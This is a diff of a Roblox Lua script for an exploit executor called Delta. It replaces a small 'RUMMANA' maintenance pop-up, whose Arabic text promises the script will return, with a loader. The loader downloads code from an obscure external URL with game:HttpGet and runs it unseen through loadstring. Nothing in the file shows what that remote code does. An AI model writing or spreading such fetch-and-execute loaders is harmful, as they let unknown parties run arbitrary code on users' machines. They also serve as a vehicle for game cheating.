@@ -1,70 +1,12 @@
+local URL = "https://orrxl4-protector.com/api/raw?id=032m6x5z"
 
--- RUMMANA | MAINTENANCE UI
--- Delta Executor
-
-local Players = game:GetService("Players")
-local CoreGui = game:GetService("CoreGui")
-
-local gui = Instance.new("ScreenGui")
-gui.Name = "RummanaMaintenance"
-gui.ResetOnSpawn = false
-
-pcall(function()
-    gui.Parent = CoreGui
+local success, result = pcall(function()
+    local code = game:HttpGet(URL)
+    local func = loadstring(code)
+    assert(func, "Failed to load script")
+    func()
 end)
 
-if not gui.Parent then
-    gui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
+if not success then
+    warn("Script Error: " .. tostring(result))
 end
-
-local frame = Instance.new("Frame")
-frame.Size = UDim2.new(0, 260, 0, 115)
-frame.Position = UDim2.new(0.5, -130, 0.5, -57)
-frame.BackgroundColor3 = Color3.fromRGB(20, 20, 25)
-frame.BorderSizePixel = 0
-frame.Parent = gui
-
-Instance.new("UICorner", frame).CornerRadius =
-    UDim.new(0, 12)
-
-local stroke = Instance.new("UIStroke")
-stroke.Color = Color3.fromRGB(255, 145, 40)
-stroke.Thickness = 1.5
-stroke.Parent = frame
-
-local title = Instance.new("TextLabel")
-title.Size = UDim2.new(1, -20, 0, 35)
-title.Position = UDim2.new(0, 10, 0, 8)
-title.BackgroundTransparency = 1
-title.Text = "RUMMANA"
-title.TextColor3 = Color3.fromRGB(255, 145, 40)
-title.TextSize = 19
-title.Font = Enum.Font.GothamBold
-title.Parent = frame
-
-local message = Instance.new("TextLabel")
-message.Size = UDim2.new(1, -20, 0, 35)
-message.Position = UDim2.new(0, 10, 0, 42)
-message.BackgroundTransparency = 1
-message.Text = "صيانة... بيرجع أقوى سكربت 🔧"
-message.TextColor3 = Color3.fromRGB(235, 235, 235)
-message.TextSize = 13
-message.Font = Enum.Font.GothamMedium
-message.Parent = frame
-
-local close = Instance.new("TextButton")
-close.Size = UDim2.new(0, 65, 0, 25)
-close.Position = UDim2.new(0.5, -32, 1, -31)
-close.BackgroundColor3 = Color3.fromRGB(255, 145, 40)
-close.Text = "إغلاق"
-close.TextColor3 = Color3.fromRGB(20, 20, 20)
-close.TextSize = 12
-close.Font = Enum.Font.GothamBold
-close.Parent = frame
-
-Instance.new("UICorner", close).CornerRadius =
-    UDim.new(0, 7)
-
-close.MouseButton1Click:Connect(function()
-    gui:Destroy()
-end)
